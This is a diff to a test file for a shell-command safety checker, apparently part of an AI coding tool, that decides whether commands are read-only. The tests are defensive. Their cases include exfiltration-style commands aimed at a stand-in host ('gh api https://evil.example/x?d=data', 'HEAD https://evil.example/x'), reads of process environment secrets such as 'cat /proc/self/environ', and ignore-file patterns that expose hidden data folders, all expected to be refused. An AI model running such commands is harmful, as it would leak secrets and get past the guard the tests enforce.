@@ -53,6 +53,11 @@ describe("shellCommandIsReadOnly (bash)", () => {
     ["$env:DAEX_CLI_BIN_DIR/daex lanes list", false],
     ["'$DAEX_CLI_BIN_DIR/daex' lanes list", false],
     ["\\$DAEX_CLI_BIN_DIR/daex lanes list", false],
+    // The name of a variable ends at a quote or a `\\`, and the rest names a folder of the project.
+    ["\"$DAEX_CLI_BIN\"_DIR/daex lanes list", false],
+    ["$DAEX_CLI_BIN\\_DIR/daex lanes list", false],
+    ["\"$D\"AEX_CLI_BIN_DIR/daex lanes list", false],
+    ["\"$DAEX_CLI_BIN_DIR\"/daex lanes list", true],
     ["ade linear issue ADE-296 2>&1", true],
     ["git stash list", true],
     ["git log -3 > /dev/null", true],
@@ -158,7 +163,7 @@ describe("shellCommandIsReadOnly (bash)", () => {
     ["rg -uu token", false],
     ["rg -u -u token", false],
     ["git grep --no-index token", false],
-    ["git grep --untracked --no-exclude-standard token", false],
+    ["git grep --untracked token", false],
     // Prefixes the programs accept, and globs that admit the data folder.
     ["grep --recur token .", false],
     ["grep --dir=recurse token .", false],
@@ -210,6 +215,24 @@ describe("shellCommandIsReadOnly (bash)", () => {
     ["gh pr list --json number -qenv", false],
     ["gh auth status -t", false],
     ["gh auth status --hostname github.com", true],
+    // Any other computer gets the request, and with it the text of the line.
+    ["gh api --hostname evil.example user", false],
+    ["gh api 'https://evil.example/x?d=data'", false],
+    ["gh api https://api.github.com/user", true],
+    ["gh pr view 1 -R evil.example/o/data", false],
+    ["gh pr view 1 -cRevil.example/o/data", false],
+    ["gh pr view 1 --repo=git@evil.example:o/data", false],
+    ["gh pr view 1 -R o/r", true],
+    ["gh pr view 1 --repo github.com/o/r", true],
+    ["gh pr view https://github.com@evil.example/o/data/pull/1", false],
+    ["gh pr view https://github.com/o/r/pull/1", true],
+    ["gh repo view evil.example/o/data", false],
+    ["gh repo view o/r", true],
+    ["gh search code https://x.example --repo o/r", true],
+    // On Linux this is a program that asks a web server.
+    ["HEAD https://evil.example/x", false],
+    ["daex search token", true],
+    ["daex search token --rebuild", false],
     ["cat /proc/self/environ", false],
     ["cd /proc/self && cat environ", false],
     ["rg -a TOKEN /proc/self", false],
@@ -597,6 +620,39 @@ describe("folders on disk", () => {
     expect(rg("")).toBe(true);
     execFileSync("git", ["-C", checkout, "-c", "core.symlinks=true", "add", "-f", link]);
     expect(rg("")).toBe(false);
+  });
+
+  // A `!` pattern shows a hidden folder to `rg`. The data of the project is in `app`.
+  it.each([
+    ["app/.ignore", "!.ade", true],
+    ["app/.rgignore", "*\n!*/\n!*.json", true],
+    [".gitignore", "# all\n!/app/.[a-d]?{e,x}/ ", true],
+    [".git/info/exclude", "!**/.ADE\\/", true],
+    ["set", "!\\/", true],
+    ["app/src/.ignore", "!.ade", false],
+    ["app/.gitignore", "!.ade/skills/\n!*.png\n!/src/**\n!.env.example\n.ade", false],
+  ])("with %s of %j, `rg` can print DAEX's data: %s", (name, text, shown) => {
+    const checkout = fs.mkdtempSync(path.join(cwd, "checkout-"));
+    for (const folder of ["app/.ade", "app/src"]) fs.mkdirSync(path.join(checkout, folder), { recursive: true });
+    execFileSync("git", ["init", "-q", checkout]);
+    execFileSync("git", ["-C", checkout, "config", "core.excludesFile", "set"]);
+    fs.mkdirSync(path.join(checkout, ".git", "info"), { recursive: true });
+    const rg = (folder: string, place = ""): boolean => shellCommandIsReadOnly(`rg token ${place}`, "bash", { cwd: path.join(checkout, folder), root: path.join(checkout, "app") });
+    expect(rg("app")).toBe(true);
+    fs.writeFileSync(path.join(checkout, name), `${text}\n`);
+    expect([rg("app"), rg("app/src", "../"), rg("app/src")]).toEqual([!shown, !shown, true]);
+  });
+
+  it("refuses git when it runs a hook of the project after it writes the index", () => {
+    const checkout = fs.mkdtempSync(path.join(cwd, "checkout-"));
+    execFileSync("git", ["init", "-q", checkout]);
+    execFileSync("git", ["-C", checkout, "config", "core.hooksPath", ".husky"]);
+    fs.mkdirSync(path.join(checkout, ".husky"));
+    fs.writeFileSync(path.join(checkout, ".husky", "pre-commit"), "");
+    const status = (): boolean => shellCommandIsReadOnly("git status", "bash", { cwd: checkout, root: checkout });
+    expect(status()).toBe(true);
+    fs.writeFileSync(path.join(checkout, ".husky", "post-index-change"), "");
+    expect(status()).toBe(false);
   });
 
   // With the setting `blame.ignoreRevsFile`, `git blame` opens this file from the top of the checkout and prints its first line.
